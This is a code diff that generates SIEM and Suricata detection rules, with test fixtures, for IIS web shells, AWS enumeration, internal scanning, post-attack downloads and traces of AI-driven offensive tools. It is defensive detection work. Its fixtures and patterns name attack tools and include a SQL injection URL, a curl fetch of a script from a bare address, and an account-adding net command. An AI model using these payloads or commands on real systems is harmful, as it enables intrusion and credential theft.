+        own("TD_SIEM_U40_W3WP_SHELL", "IIS worker process started a shell or archive tool", "MEDIUM", "T1505.003", {"category": "process_creation"},
+            {"shell": [w3wp_child], "config": config_read}, "shell and not config", None),
+        own("TD_SIEM_U40_W3WP_WRITE", "IIS worker process wrote an ASPX file or a copied config or log file (pwn, cfg, wc or el names)", "MEDIUM", "T1505.003", fe,
+            {"w3wp": [[c("Image", ["re"], r"(?i)(?:^|[\\/])w3wp\.exe$")]],
+             "name": [[c("TargetFilename", ["endswith"], ".aspx")], [c("TargetFilename", ["re"], r"(?i)[\\/](pwn[^\\/]*\.aspx|cfg[^\\/]*\.txt|wc[^\\/]*\.txt|el[^\\/]*\.txt)$")]],
+             "op": [[c("FileOp", [], "create")]]}, "w3wp and name and op", None),
+        own("TD_SIEM_U40_AWS_SERVICES", "AWS List, Get or Describe calls across eight or more services from one address in 30 minutes", "LOW", "T1580", ct_ls,
+            aws_enum, "enum", {"type": "value_count", "group_by": ["sourceIPAddress"], "field": "eventSource", "timespan": "30m", "gte": 8}),
+        own("TD_SIEM_U40_AWS_CALLS", "100 or more AWS List, Get or Describe calls from one address in 30 minutes", "LOW", "T1580", ct_ls,
+            aws_enum, "enum", {"type": "event_count", "group_by": ["sourceIPAddress"], "timespan": "30m", "gte": 100}),
+        dict(id="TD_SIEM_U40", title="AWS enumeration burst: 100 or more calls across eight or more services from one address in 30 minutes (AntiFox)",
+             sev="MEDIUM", attack="T1580",
+             corr={"type": "temporal", "rules": ["TD_SIEM_U40_AWS_SERVICES", "TD_SIEM_U40_AWS_CALLS"], "group_by": ["sourceIPAddress"], "timespan": "30m"})],
+        fixtures=[(["TD_SIEM_U40", "TD_SIEM_U40_AWS_SERVICES", "TD_SIEM_U40_AWS_CALLS", "TD_SIEM_U40_W3WP_CONFIG"], [w3wp(0, ps, cfg)] + burst(100, enum, start=3600, step=10)),
+                  (["TD_SIEM_U40_AWS_CALLS", "TD_SIEM_U40_W3WP_SHELL"],
+                   [w3wp(0, "C:\\Windows\\System32\\whoami.exe", "whoami /priv")] + burst(100, lambda i, s: enum(i, s, nsvc=7), start=3600, step=10)),
+                  (["TD_SIEM_U40_AWS_SERVICES", "TD_SIEM_U40_W3WP_WRITE"],
+                   [w3wp_file(0, "C:\\inetpub\\wwwroot\\upload\\pwn1.aspx")] + burst(99, enum, start=3600, step=10)),
+                  ([], [w3wp_file(0, "C:\\inetpub\\wwwroot\\upload\\notes.txt"), w3wp(1, "C:\\Windows\\System32\\notepad.exe", "notepad")])]))
+
+    # U42: ARTEX noise-profile scanner flags and bbot output runs (hunt 28), and the
+    # console sign-in or a session token in a URL on port 8787 (hunt 29).
+    noise = r"--max-rate 2 --max-retries 2|-rate-limit 2 -c 1|-rl 2 -[tc] 1|-rate 2 -t 1|--rate-limit 2 --workers 1|--delay=0\.(5|2|05)\b"
+    def tool(s, image, line):
+        return winx(s, 1, {"Image": image, "CommandLine": line, "ParentImage": "/bin/bash"}, computer="web1", sysmon=True)
+    def proxied(s, url, ip="10.0.0.9"):
+        return {"fmt": "squid", "file": "access.log", "line": f"{SIEM_T0 + s:.3f}    120 {ip} TCP_MISS/200 512 GET {url} - HIER_DIRECT/203.0.113.30 application/json"}
+    out.append(dict(unit="U42", ref=FSH + "artex/sentinel/hunting/28-artex-running-on-a-monitored-host.kql:33-41", anchor=noise, rules=[
+        own("TD_SIEM_U42_NOISE", "Scanner run with ARTEX's noise-profile rate flags, or a bbot run writing bbot-output", "MEDIUM", "T1588.002",
+            {"category": "process_creation"},
+            {"flags": [[c("CommandLine", ["re"], noise), c("Image", ["re"], r"(?i)(?:^|[\\/])(?:nmap|nuclei|httpx|katana|ffuf|dalfox|python3|sqlmap)$")]],
+             "bbot": [[c("CommandLine", ["re"], r"-o bbot-output")]]}, "flags or bbot", None),
+        own("TD_SIEM_U42_CONSOLE", "ARTEX console sign-in or session token in a URL on port 8787", "MEDIUM", "T1071.001", {"category": "proxy"},
+            {"port": [[c("c-uri", ["contains"], ":8787/")]],
+             "signin": [[c("c-uri", ["re"], r"(?i)/api/(?:auth/status|auth/login|ready)(?:[^a-z0-9]|$)")]],
+             "token": [[c("c-uri", ["contains", "cased"], "token=ey")]]}, "port and (signin or token)", None,
+            refs=[FSH + "artex/sentinel/hunting/29-artex-console-traffic-in-proxy-logs.kql:23-30"],
+            desc="Only the URL form is read (a proxy log names no destination port otherwise).")],
+        fixtures=[(["TD_SIEM_U42_NOISE"], [tool(0, "/usr/bin/nuclei", "nuclei -u https://shop.example -rl 2 -c 1")]),
+                  (["TD_SIEM_U42_NOISE"], [tool(0, "/usr/bin/python3", "bbot -t example.com -o bbot-output")]),
+                  ([], [tool(0, "/usr/bin/nuclei", "nuclei -u https://shop.example -rl 20 -c 10")]),
+                  (["TD_SIEM_U42_CONSOLE"], [proxied(0, "http://203.0.113.40:8787/api/auth/status")]),
+                  ([], [proxied(0, "http://203.0.113.40:8080/api/auth/status")])]))
+    # SURI 3801080 and 3801081: an inside host scanning, read from EVE flow records
+    # (the signatures count packets with given TCP flags under a threshold).
+    suri_ls = {"product": "suricata", "category": "network"}
+    home = c("src_ip", ["cidr", "expand"], *HOME)
+    def flow(i, s, ts="02", tc="14", src="10.0.0.9", dst="10.0.0.20", port=None, syn=True):
+        return ev(s, "flow", src_ip=src, dest_ip=dst, dest_port=port if port is not None else 1000 + i, src_port=40000 + i,
+                  flow={"pkts_toserver": 1, "pkts_toclient": 1, "bytes_toserver": 60, "bytes_toclient": 54, "state": "closed", "reason": "timeout"},
+                  tcp={"tcp_flags": "16", "tcp_flags_ts": ts, "tcp_flags_tc": tc, "syn": syn, "rst": tc == "14", "state": "closed"})
+    rates = "behaviors/suricata/rates-and-sequences.rules"
+    out.append(dict(unit="SURI-behaviors-3801080-18", ref=rates + ":20", anchor="sid:3801080;", rules=[
+        own("TD_SURI_3801080_NATIVE", "TD Scan from an inside host, 50 refused connections in 10 seconds", "LOW", "T1046", suri_ls,
+            {"refused": [[c("event_type", ["cased"], "flow"), c("proto", ["cased"], "TCP"), c("tcp.tcp_flags_ts", [], "02"), c("tcp.tcp_flags_tc", [], "14"), home]]},
+            "refused", {"type": "event_count", "group_by": ["src_ip"], "timespan": "10s", "gte": 50},
+            desc="Read from Suricata EVE flow records: a flow whose client sent only a SYN and whose server answered only RST and ACK is one refused connection, "
+                 "counted per inside client as the signature's threshold (track by_dst on the RST-ACK) does.")],
+        fixtures=[(["TD_SURI_3801080_NATIVE"], burst(50, flow, step=0.1)),
+                  ([], burst(49, flow, step=0.1) + [flow(49, 5, tc="12")]),  # the last one was accepted (SYN-ACK)
+                  ([], burst(50, lambda i, s: flow(i, s, src="203.0.113.9"), step=0.1))]))
+    odd = r"^(?:[1-9]\d{0,2}|10[01]\d|102[0-3])$"
+    usual = ["21", "22", "25", "43", "53", "80", "110", "119", "143", "443", "465", "563", "587", "853", "873", "989", "990", "993", "995"]
+    out.append(dict(unit="SURI-behaviors-3801081-19", ref=rates + ":23", anchor="sid:3801081;", rules=[
+        own("TD_SURI_3801081_NATIVE", "TD Scan from an inside host, 30 new connections in a minute to outside ports ordinary clients do not use", "LOW", "T1046", suri_ls,
+            {"syn": [[c("event_type", ["cased"], "flow"), c("proto", ["cased"], "TCP"), c("tcp.syn", [], "true"), home, c("dest_port", ["re"], odd)]],
+             "inside_dst": [[c("dest_ip", ["cidr", "expand"], *HOME)]], "usual": [[c("dest_port", ["num"], *usual)]]},
+            "syn and not inside_dst and not usual", {"type": "event_count", "group_by": ["src_ip"], "timespan": "60s", "gte": 30},
+            desc="Read from Suricata EVE flow records: each TCP flow the inside host opened with a SYN is one new connection (Suricata counts SYN packets, so retransmits count there and not here).")],
+        fixtures=[(["TD_SURI_3801081_NATIVE"], burst(30, lambda i, s: flow(i, s, tc="14", dst="203.0.113.20", port=200 + i), step=1)),
+                  ([], burst(29, lambda i, s: flow(i, s, tc="14", dst="203.0.113.20", port=200 + i), step=1) + [flow(29, 30, dst="203.0.113.20", port=443)]),
+                  ([], burst(30, lambda i, s: flow(i, s, tc="14", dst="10.0.5.20", port=200 + i), step=1))]))
+
+    # SURI 3801135: a web server that received a web attack downloads from a bare
+    # address with a command-line tool within two minutes. The URL and header
+    # markers (the signatures that set td.web.attacked) and the download signature
+    # are converted by native_rule without their xbits, and joined in order on
+    # the server address (marker dest_ip, download src_ip).
+    marks, mark_conds, skipped = {}, [], []
+    for sid, head, o in suri_lines(td, rates):
+        if not any(k == "xbits" and v.startswith("set,td.web.attacked") for k, v in o):
+            continue
+        try:
+            nr, _ = native_rule(head, [(k, v) for k, v in o if k not in ("xbits", "noalert", "flowbits")], sid, {"id": "TD_SURI_" + sid}, {})
+        except Unsupported as e:
+            skipped.append(f"{sid} ({e})")
+            continue
+        s = nr["match"]["selections"]
+        marks.update({f"m{sid}_{k}": v for k, v in s.items()})
+        mark_conds.append("(" + re.sub(r"\b(match|not_\d+)\b", lambda m: f"m{sid}_{m.group(1)}", nr["match"]["condition"]) + ")")
+    dl = next(((h, o) for sid, h, o in suri_lines(td, rates) if sid == "3801135"), None)
+    if dl is None:
+        sys.exit(f"{rates}: sid 3801135 is gone; re-port it")
+    dnr, _ = native_rule(dl[0], [(k, v) for k, v in dl[1] if k != "xbits"], "3801135", {"id": "TD_SURI_3801135"}, {})
+    def ehttp(s, src, dst, url, ua="Mozilla/5.0", host="shop.example"):
+        return ev(s, "http", src_ip=src, dest_ip=dst, dest_port=80, http={"hostname": host, "url": url, "http_method": "GET", "status": 200, "http_user_agent": ua})
+    attack = ehttp(0, "203.0.113.9", "10.0.0.5", "/item.php?id=1%27%20union%20select%20password%20from%20users--")
+    fetch = lambda s, src="10.0.0.5": ehttp(s, src, "203.0.113.66", "/x.sh", ua="curl/8.5.0", host="203.0.113.66")
+    out.append(dict(unit="SURI-behaviors-3801135-21", ref=rates + ":32-45,54", anchor="sid:3801135;", rules=[
+        own("TD_SIEM_SURI_3801135_MARK", "Web attack marker in a request to an inside web server (URL or header)", "LOW", "T1190", suri_ls, marks, " or ".join(mark_conds), None,
+            desc="The markers of rates-and-sequences.rules without their xbits; the ones native_rule cannot convert are left out: " + ", ".join(skipped) + "."),
+        own("TD_SIEM_SURI_3801135_DOWNLOAD", "Inside web server fetched over HTTP from a bare address with a command-line tool", "LOW", "T1105", suri_ls,
+            dnr["match"]["selections"], dnr["match"]["condition"], None, desc="sid 3801135 without its xbits condition."),
+        dict(id="TD_SURI_3801135_NATIVE", title="TD Web server downloaded from a bare address with a command-line tool within two minutes of a web attack",
+             sev="MEDIUM", attack="T1105",
+             corr={"type": "temporal_ordered", "rules": ["TD_SIEM_SURI_3801135_MARK", "TD_SIEM_SURI_3801135_DOWNLOAD"], "group_by": ["server"],
+                   "aliases": {"server": {"TD_SIEM_SURI_3801135_MARK": "dest_ip", "TD_SIEM_SURI_3801135_DOWNLOAD": "src_ip"}}, "timespan": "120s"})],
+        fixtures=[(["TD_SURI_3801135_NATIVE", "TD_SIEM_SURI_3801135_MARK", "TD_SIEM_SURI_3801135_DOWNLOAD"], [attack, fetch(30)]),
+                  (["TD_SIEM_SURI_3801135_MARK", "TD_SIEM_SURI_3801135_DOWNLOAD"], [attack, fetch(30, src="10.0.0.6")]),  # another server
+                  (["TD_SIEM_SURI_3801135_MARK", "TD_SIEM_SURI_3801135_DOWNLOAD"], [attack, fetch(150)]),  # after two minutes
+                  (["TD_SIEM_SURI_3801135_MARK", "TD_SIEM_SURI_3801135_DOWNLOAD"], [fetch(0), ehttp(30, "203.0.113.9", "10.0.0.5", attack["line"]["http"]["url"])]),  # wrong order
+                  ([], [ehttp(0, "203.0.113.9", "10.0.0.5", "/item.php?id=1"),
+                        ehttp(30, "10.0.0.5", "203.0.113.66", "/x.sh", ua="curl/8.5.0", host="downloads.example.org")])]))
+
+    return out + siem_ports_u46() + siem_ports_listeners()
+
+
+def siem_ports_u46():
+    """U46: single-event literals from the framework hunts that no pack rule or IOC matches."""
+    proc, fev = {"category": "process_creation"}, {"category": "file_event"}
+    webs, prx = {"category": "webserver"}, {"category": "proxy"}
+    ip = "203.0.113.7"
+
+    def ends(*names):  # KQL FileName: the basename after either separator
+        return [s + n for n in names for s in ("/", "\\")]
+
+    def p1(s, cmd, image="/usr/bin/python3", pcmd="/bin/bash", pimg="/usr/bin/bash"):
+        return winx(s, 1, {"Image": image, "CommandLine": cmd, "ParentImage": pimg, "ParentCommandLine": pcmd}, computer="ws1", sysmon=True)
+
+    def f11(s, target, image="/usr/bin/python3"):
+        return winx(s, 11, {"Image": image, "TargetFilename": target}, computer="ws1", sysmon=True)
+
+    def hz(s, uri, ua="Mozilla/5.0", host="h.test", port=80, method="GET"):
+        return zk("http", s, method=method, host=host, uri=uri, user_agent=ua, status_code=200, id__resp_p=port)
+
+    out = []
+
+    def fw(name, f):
+        return FSH + name + "/sentinel/hunting/" + f
+
+    out.append(dict(unit="U46", ref=fw("agent-zero", "01-agent-zero-on-a-host-or-exposed.kql:22-25"),
+                    anchor=r'ProcessCommandLine matches regex @"/a0/(run_ui|run_tunnel)\.py"', rules=[
+        own("TD_SIEM_U46_AGENT_ZERO_UI", "Agent Zero web UI started from /a0/run_ui.py", "MEDIUM", "T1588.002", proc,
+            {"ui": [[c("CommandLine", ["contains", "cased"], "/a0/run_ui.py")]]}, "ui", None,
+            desc="The run_tunnel.py half of the regex is in TD_PROC_CREATION_AGENT_ZERO_CONTAINER_OR_TUNNEL.")],
+        fixtures=[(["TD_SIEM_U46_AGENT_ZERO_UI"], [p1(0, "python /a0/run_ui.py --port=80")]),
+                  ([], [p1(0, "python /a1/run_ui.py --port=80")])]))
+
+    out.append(dict(unit="U46", ref=fw("ares", "03-ares-markers-in-web-and-proxy-logs.kql:14-18"),
+                    anchor='csMethod == "HEAD" and csUriStem =~ "/certsrv/certfnsh.asp"', rules=[
+        own("TD_SIEM_U46_ARES_ESC8", "HEAD /certsrv/certfnsh.asp with no user agent in a web server log (Ares ESC8 probe)", "MEDIUM", "T1649", webs,
+            {"probe": [[c("cs-method", ["cased"], "HEAD"), c("cs-uri-stem", [], "/certsrv/certfnsh.asp")]],
+             "ua": [[c("cs-user-agent", ["re"], r"^(.{2,}|[^-])$")]]}, "probe and not ua", None,
+            desc="Only the W3CIISLog branch: a Squid log line cannot tell an empty user agent apart from an unlogged one. "
+                 "TD_SURI_3813446_NATIVE covers the same probe on Suricata and pcap records.")],
+        fixtures=[(["TD_SIEM_U46_ARES_ESC8"], [web(0, ip, "/certsrv/certfnsh.asp", ua="-", method="HEAD")]),
+                  ([], [web(0, ip, "/certsrv/certfnsh.asp", ua="-", method="GET")]),
+                  ([], [web(0, ip, "/certsrv/certfnsh.asp", ua="curl/8.5.0", method="HEAD")])]))
+
+    xray = ends("xray_linux_amd64", "xray_windows_amd64.exe", "xray_darwin_amd64")
+    out.append(dict(unit="U46", ref=fw("autopt", "01-autopt-on-a-host.kql:16-21"),
+                    anchor='FileName in~ ("xray_linux_amd64", "xray_windows_amd64.exe", "xray_darwin_amd64") and ProcessCommandLine has " ws --url "', rules=[
+        own("TD_SIEM_U46_AUTOPT_XRAY", "xray web scanner started the way AutoPT runs it (ws --url)", "MEDIUM", "T1595.002", proc,
+            {"xray": [[c("Image", ["endswith"], *xray), c("CommandLine", ["contains"], " ws --url ")]]}, "xray", None)],
+        fixtures=[(["TD_SIEM_U46_AUTOPT_XRAY"], [p1(0, "/opt/xray_linux_amd64 ws --url http://10.0.0.5/ --json-output o.json", image="/opt/xray_linux_amd64")]),
+                  ([], [p1(0, "/opt/xray_linux_amd64 version", image="/opt/xray_linux_amd64")])]))
+
+    out.append(dict(unit="U46", ref=fw("autopt", "03-autopt-markers-in-web-and-proxy-logs.kql:15-23"),
+                    anchor='"/api/docker/envs", "/api/docker/start"', rules=[
+        own("TD_SIEM_U46_AUTOPT_DOCKER_START", "AutoPT console path /api/docker/start through the proxy", "LOW", "T1071.001", prx,
+            {"path": [[c("c-uri", ["contains"], "/api/docker/start")]]}, "path", None,
+            desc="The fourth console path; TD_PROXY_AUTOPT_CONSOLE_OR_VULHUB_FETCH has the other three. A bare path: other consoles may use it.")],
+        fixtures=[(["TD_SIEM_U46_AUTOPT_DOCKER_START"], [hz(0, "/api/docker/start?env=struts2")]),
+                  ([], [hz(0, "/api/docker/stop?env=struts2")])]))
+
+    out.append(dict(unit="U46", ref=fw("autoredteam", "01-autoredteam-on-a-host.kql:27-29"),
+                    anchor='FileName startswith "autoredteam_rapor_" and FileName endswith ".pdf"', rules=[
+        own("TD_SIEM_U46_AUTOREDTEAM_REPORT", "AutoRedTeam PDF report written (autoredteam_rapor_*.pdf)", "MEDIUM", "T1059.004", fev,
+            {"report": [[c("TargetFilename", ["re"], r"(?i)(^|[/\\])autoredteam_rapor_[^/\\]*\.pdf$")]]}, "report", None)],
+        fixtures=[(["TD_SIEM_U46_AUTOREDTEAM_REPORT"], [f11(0, "/root/out/autoredteam_rapor_20261201.pdf")]),
+                  ([], [f11(0, "/root/out/autoredteam_rapor_20261201.md")])]))
+
+    blitz = r"(?i)evil-blitz\.example\.com|blitzstrike-ssrf-canary|x-blitzstrike|bs-nonexistent-|__blitz_xss__|zzblitz|blitzstrike_pollution_canary"
+    out.append(dict(unit="U46", ref=fw("blitzstrike", "03-blitzstrike-markers-in-web-and-proxy-logs.kql:19-28"),
+                    anchor='let Markers = @"(?i)evil-blitz', rules=[
+        own("TD_SIEM_U46_BLITZSTRIKE_WEB", "Blitz Strike marker in the request path, or its pollution canary in the query", "MEDIUM", "T1595.002", webs,
+            {"stem": [[c("cs-uri-stem", ["re"], blitz)]], "query": [[c("cs-uri-query", ["contains"], "blitzstrike_pollution_canary")]]}, "stem or query", None,
+            desc="TD_WEB_BLITZSTRIKE_SCAN_MARKERS covers the other markers in the query, the user agents and the host."),
+        own("TD_SIEM_U46_BLITZSTRIKE_PROXY", "Blitz Strike marker, marker host or recon-agent user agent through the proxy", "MEDIUM", "T1595.002", prx,
+            {"url": [[c("c-uri", ["re"], blitz.replace("|blitzstrike-ssrf-canary", ""))]], "host": [[c("cs-host", [], "bs-marker.example.com")]],
+             "ua": [[c("c-useragent", ["cased"], "Mozilla/5.0 (recon-agent)")]]}, "url or host or ua", None,
+            desc="TD_PROXY_BLITZSTRIKE_SSRF_CANARY_OR_USER_AGENT covers the SSRF canary and user agents that contain blitzstrike.")],
+        fixtures=[(["TD_SIEM_U46_BLITZSTRIKE_WEB"], [web(0, ip, "/__blitz_xss__/x")]),
+                  ([], [web(0, ip, "/blitz_xss/x")]),
+                  (["TD_SIEM_U46_BLITZSTRIKE_PROXY"], [hz(0, "/a?x=zzblitz")]),
+                  (["TD_SIEM_U46_BLITZSTRIKE_PROXY"], [hz(0, "/", ua="Mozilla/5.0 (recon-agent)")]),
+                  ([], [hz(0, "/a?x=blitzstrike-ssrf-canary", ua="Mozilla/5.0 (recon)")])]))
+
+    out.append(dict(unit="U46", ref=fw("breachweave", "03-breachweave-markers-in-web-and-proxy-logs.kql:14-26"),
+                    anchor=r'let Console = @"/api/(runtime/solvers|runtime/stream', rules=[
+        own("TD_SIEM_U46_BREACHWEAVE_CONSOLE", "BreachWeave console API call through the proxy", "LOW", "T1071.001", prx,
+            {"api": [[c("c-uri", ["re"], r"/api/(runtime/stream|config/providers|config/api-keys|config/host-settings|auth/settings)|/stream\?token=eyJ")]]},
+            "api", None,
+            desc="/api/runtime/solvers is an IOC value. Paths such as /api/auth/settings are common, so treat a match as a lead.")],
+        fixtures=[(["TD_SIEM_U46_BREACHWEAVE_CONSOLE"], [hz(0, "/api/config/api-keys")]),
+                  (["TD_SIEM_U46_BREACHWEAVE_CONSOLE"], [hz(0, "/api/runtime/x/stream?token=eyJhbGciOi")]),
+                  ([], [hz(0, "/api/config/theme")])]))
+
+    java = ends("java", "java.exe", "javaw.exe", "BurpSuitePro", "BurpSuitePro.exe", "BurpSuiteCommunity", "BurpSuiteCommunity.exe")
+    clis = ends("claude", "claude.exe", "codex", "codex.exe", "gemini", "gemini.cmd", "opencode", "opencode.exe", "copilot", "copilot.cmd")
+    burp = "/opt/BurpSuitePro/jre/bin/java -jar /opt/BurpSuitePro/burpsuite_pro.jar"
+    out.append(dict(unit="U46", ref=fw("burp-ai-agent", "01-burp-ai-agent-on-a-host.kql:17-30"),
+                    anchor='InitiatingProcessFileName in~ (JavaNames) and InitiatingProcessCommandLine contains "burp" and FileName in~ (CliNames)', rules=[
+        own("TD_SIEM_U46_BURP_AI_AGENT_CLI", "Coding agent CLI started by Burp Suite (Burp AI Agent CLI backend)", "MEDIUM", "T1588.002", proc,
+            {"cli": [[c("ParentImage", ["endswith"], *java), c("ParentCommandLine", ["contains"], "burp"), c("Image", ["endswith"], *clis)]]}, "cli", None)],
+        fixtures=[(["TD_SIEM_U46_BURP_AI_AGENT_CLI"], [p1(0, "gemini -p analyze", image="/usr/local/bin/gemini", pimg="/opt/BurpSuitePro/jre/bin/java", pcmd=burp)]),
+                  ([], [p1(0, "gemini -p analyze", image="/usr/local/bin/gemini", pimg="/opt/idea/jbr/bin/java", pcmd="/opt/idea/jbr/bin/java -jar idea.jar")])]))
+
+    out.append(dict(unit="U46", ref=fw("cai", "03-cai-telemetry-api-and-fetch-markers-in-network-logs.kql:25-28"),
+                    anchor='RequestURL has "/messages/stream_tokens"', rules=[
+        own("TD_SIEM_U46_CAI_STREAM_TOKENS", "CAI API route /messages/stream_tokens through the proxy", "LOW", "T1071.001", prx,
+            {"api": [[c("c-uri", ["contains"], "/messages/stream_tokens")]]}, "api", None,
+            desc="KQL has is a whole-token match; contains is wider. The other routes and hosts of this branch are IOC values or in TD_PROXY_CAI_TELEMETRY_UPLOAD_OR_GATEWAY.")],
+        fixtures=[(["TD_SIEM_U46_CAI_STREAM_TOKENS"], [hz(0, "/v1/messages/stream_tokens")]),
+                  ([], [hz(0, "/v1/messages/stream")])]))
+
+    out.append(dict(unit="U46", ref=fw("cairn", "03-cairn-server-dispatcher-and-workers-on-a-host.kql:17-29"),
+                    anchor='"--startup-healthcheck-only", "dispatch.local.example.yaml"', rules=[
+        own("TD_SIEM_U46_CAIRN_PROCESS", "Cairn server, health check or local dispatcher configuration on a command line", "MEDIUM", "T1588.002", proc,
+            {"cmd": [[c("CommandLine", ["contains"], "cairn serve", "--startup-healthcheck-only", "dispatch.local.example.yaml")],
+                     [c("CommandLine", ["contains", "all"], "uv run", "--project cairn")]]}, "cmd", None,
+            desc="The other markers of this branch are in TD_PROC_CREATION_LNX_CAIRN_WORKER_COMMAND_LINE or are IOC values."),
+        own("TD_SIEM_U46_CAIRN_DB", "Cairn database cairn.db written under /share/cairn/", "MEDIUM", "T1588.002", fev,
+            {"db": [[c("TargetFilename", ["contains"], "/share/cairn/"), c("TargetFilename", ["endswith", "cased"], "/cairn.db")]]}, "db", None)],
+        fixtures=[(["TD_SIEM_U46_CAIRN_PROCESS"], [p1(0, "uv run --project cairn cairn serve --host 0.0.0.0")]),
+                  ([], [p1(0, "uv run --project carin python app.py")]),
+                  (["TD_SIEM_U46_CAIRN_DB"], [f11(0, "/home/op/.local/share/cairn/cairn.db")]),
+                  ([], [f11(0, "/home/op/.local/share/cairn/cairn.db-wal")])]))
+
+    out.append(dict(unit="U46", ref=fw("cyber-autoagent", "04-threat-emulation-markers-on-targets.kql:23-26"),
+                    anchor=r'ProcessCommandLine matches regex @"(?i)\semu_\w+"', rules=[
+        own("TD_SIEM_U46_CYBER_AUTOAGENT_EMULATION", "Threat emulation account emu_* added with net, or an emulation_* program started", "MEDIUM", "T1059",
+            proc, {"net": [[c("Image", ["endswith"], *ends("net.exe", "net1.exe")), c("CommandLine", ["contains"], " /add"),
+                            c("CommandLine", ["re"], r"(?i)\semu_\w+")]],
+                   "prog": [[c("Image", ["re"], r"(?i)(^|[/\\])emulation_[^/\\]*$")]]}, "net or prog", None,
+            desc="The EmulationMarkers and .emulation_marker_ command-line markers are IOC values.")],
+        fixtures=[(["TD_SIEM_U46_CYBER_AUTOAGENT_EMULATION"], [p1(0, "net user emu_admin P@ss1 /add", image=r"C:\Windows\System32\net.exe")]),
+                  ([], [p1(0, "net user backup_admin P@ss1 /add", image=r"C:\Windows\System32\net.exe")]),
+                  (["TD_SIEM_U46_CYBER_AUTOAGENT_EMULATION"], [p1(0, "emulation_beacon.exe", image=r"C:\Users\Public\emulation_beacon.exe")])]))
+
+    out.append(dict(unit="U46", ref=fw("guardian", "01-guardian-on-a-host.kql:19-34"),
+                    anchor='"crackmapexec", "theHarvester", "schemathesis", "curl", "prowler", "trivy", "semgrep", "gitleaks"', rules=[
+        own("TD_SIEM_U46_GUARDIAN_SCANNER_CHILD", "trivy, semgrep, gitleaks or prowler started by the Guardian CLI", "MEDIUM", "T1595.002", proc,
+            {"tool": [[c("Image", ["endswith"], *ends("trivy", "semgrep", "gitleaks", "prowler")),
+                       c("ParentCommandLine", ["contains"], " -m cli.main ", "/bin/guardian ", "\\Scripts\\guardian.exe ")]]}, "tool", None,
+            desc="TD_PROC_CREATION_GUARDIAN_TOOL_CHILD covers the other tools of the list.")],
+        fixtures=[(["TD_SIEM_U46_GUARDIAN_SCANNER_CHILD"], [p1(0, "gitleaks detect -s .", image="/usr/bin/gitleaks", pcmd="/usr/bin/python3 -m cli.main scan --target x")]),
+                  ([], [p1(0, "gitleaks detect -s .", image="/usr/bin/gitleaks", pcmd="/usr/bin/python3 -m pre_commit run")])]))
+
+    weak = ["callback=myFunction", "filter=status%3Aactive", "region=North+America", "expand=details%2Cowner", "fields=id%2Cname%2Cstatus",
+            "search=example+query"]
+    q = "/api/items?filter=status%3Aactive"
+    out.append(dict(unit="U46", ref=fw("hackingbuddygpt", "03-hackingbuddygpt-markers-in-web-and-proxy-logs.kql:15-24"),
+                    anchor='(Url has_any (Weak) and UA startswith "python-requests/")', rules=[
+        own("TD_SIEM_U46_HACKINGBUDDYGPT_WEB", "hackingBuddyGPT placeholder query value from python-requests", "LOW", "T1595.003", webs,
+            {"weak": [[c("cs-uri-query", ["contains"], *weak), c("cs-user-agent", ["startswith"], "python-requests/")]]}, "weak", None,
+            desc="Weak values only count with the python-requests user agent; the strong values are in TD_WEB_HACKINGBUDDYGPT_API_DISCOVERY_VALUES."),
+        own("TD_SIEM_U46_HACKINGBUDDYGPT_PROXY", "hackingBuddyGPT placeholder query value from python-requests through the proxy", "LOW", "T1595.003", prx,
+            {"weak": [[c("c-uri", ["contains"], *weak), c("c-useragent", ["startswith"], "python-requests/")]]}, "weak", None)],
+        fixtures=[(["TD_SIEM_U46_HACKINGBUDDYGPT_WEB"], [web(0, ip, q, ua="python-requests/2.31.0")]),
+                  ([], [web(0, ip, q, ua="Mozilla/5.0")]),
+                  (["TD_SIEM_U46_HACKINGBUDDYGPT_WEB", "TD_SIEM_U46_HACKINGBUDDYGPT_PROXY"], [hz(0, q, ua="python-requests/2.31.0")]),
+                  ([], [hz(0, q, ua="curl/8.5.0")])]))
+
+    hermes = r"(^|[/\\\s])hermes(\.exe)?(\s|$)|hermes_cli|run_agent\.py|/\.hermes/|hermes-agent"
+    tools = ends("nmap", "masscan", "naabu", "nuclei", "sqlmap", "ffuf", "gobuster", "hydra", "netexec", "nxc", "kerbrute", "linpeas.sh",
+                 "msfconsole", "chisel", "frp", "frpc", "socat", "ncat", "nc", "suo5")
+    out.append(dict(unit="U46", ref=fw("hermes", "01-hermes-in-attack-mode-on-a-host.kql:17-36"),
+                    anchor=r'ProcessCommandLine matches regex @"linpeas|pspy|http\.server|hive_rce|suo5"', rules=[
+        own("TD_SIEM_U46_HERMES_CHILD_TOOLS", "Attack tool, enumeration script or file server started by Hermes", "MEDIUM", "T1059", proc,
+            {"parent": [[c("ParentCommandLine", ["re"], hermes)]], "tool": [[c("Image", ["endswith"], *tools)],
+                                                                       [c("CommandLine", ["re"], r"linpeas|pspy|http\.server|hive_rce|suo5")]]},
+            "parent and tool", None,
+            desc="The grandparent test (InitiatingProcessParentFileName =~ hermes) is left out: process records carry no grandparent.")],
+        fixtures=[(["TD_SIEM_U46_HERMES_CHILD_TOOLS"], [p1(0, "./pspy64 -pf -i 1000", image="/tmp/pspy64", pcmd="/usr/bin/python3 /root/.hermes/run_agent.py --yolo")]),
+                  ([], [p1(0, "./pspy64 -pf -i 1000", image="/tmp/pspy64", pcmd="/usr/bin/python3 /root/tools/agent.py")]),
+                  (["TD_SIEM_U46_HERMES_CHILD_TOOLS"], [p1(0, "nmap -sV 10.0.0.5", image="/usr/bin/nmap", pcmd="hermes chat")])]))
+
+    call00 = r"call_00_[A-Za-z0-9]{8,}\.txt"
+    out.append(dict(unit="U46", ref=fw("hermes", "04-hermes-consoles-telegram-and-exposed-results.kql:32-37"),
+                    anchor=r'Url matches regex @"call_00_[A-Za-z0-9]{8,}\.txt" or Url contains "/.hermes/"', rules=[
+        own("TD_SIEM_U46_HERMES_RESULTS_WEB", "Hermes tool output (call_00_*.txt or /.hermes/) requested from a web server", "MEDIUM", "T1071.001", webs,
+            {"url": [[c("cs-uri-stem", ["re"], call00)], [c("cs-uri-stem", ["contains"], "/.hermes/")]]}, "url", None,
+            desc="/hermes-results/ is an IOC value."),
+        own("TD_SIEM_U46_HERMES_RESULTS_PROXY", "Hermes tool output (call_00_*.txt or /.hermes/) fetched through the proxy", "MEDIUM", "T1071.001", prx,
+            {"url": [[c("c-uri", ["re"], call00)], [c("c-uri", ["contains"], "/.hermes/")]]}, "url", None)],
+        fixtures=[(["TD_SIEM_U46_HERMES_RESULTS_WEB"], [web(0, ip, "/out/call_00_Ab12Cd34Ef.txt")]),
+                  ([], [web(0, ip, "/out/call_00_Ab12.txt")]),
